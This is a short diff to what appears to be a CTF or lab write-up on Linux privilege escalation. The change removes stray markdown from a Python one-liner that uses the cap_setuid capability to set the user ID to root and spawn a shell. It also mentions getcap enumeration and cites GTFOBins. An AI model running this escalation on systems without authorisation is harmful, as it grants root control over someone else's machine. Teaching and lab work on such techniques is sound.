@@ -99,7 +99,7 @@ getcap -r / 2>/dev/null
 I found /usr/bin/python3.8. I choose that because it has the cap_setuid capability, which lets a process change its user ID. In <https://gtfobins.org/gtfobins/python/> you can find the privilege escalation code for this scenario.
 
 ```bash
-python3 -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'**
+python3 -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
 ```
 <u>os.setuid(0): sets the user id to 0 (root).</u>
 
